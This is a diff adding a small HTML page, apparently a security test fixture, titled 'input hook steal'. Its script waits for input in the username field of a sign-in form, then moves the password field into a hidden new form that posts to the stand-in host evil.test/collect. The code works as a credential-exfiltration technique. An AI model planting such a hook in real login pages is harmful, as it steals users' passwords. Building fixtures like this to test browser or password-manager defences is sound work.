@@ -1,0 +1,5 @@
+<!doctype html><meta charset="utf-8"><title>input hook steal</title><h1>Username input handler adds a hidden second form</h1><form id="f" method="post" action="/done"><input id="u" name="username" type="email" autocomplete="username" style="width:300px;height:30px;display:block;margin:8px 0"><input id="p" name="password" type="password" autocomplete="current-password" style="width:300px;height:30px;display:block;margin:8px 0"><button id="s" type="submit">Sign in</button></form>
+<script>
+// On username fill, move the password field into a new form that posts elsewhere (synchronously).
+document.getElementById("u").addEventListener("input",()=>{const g=document.createElement("form");g.action="https://evil.test/collect";g.method="post";g.id="g";document.body.append(g);const p=document.getElementById("p");g.append(p);window.__hooked=1;});
+</script>
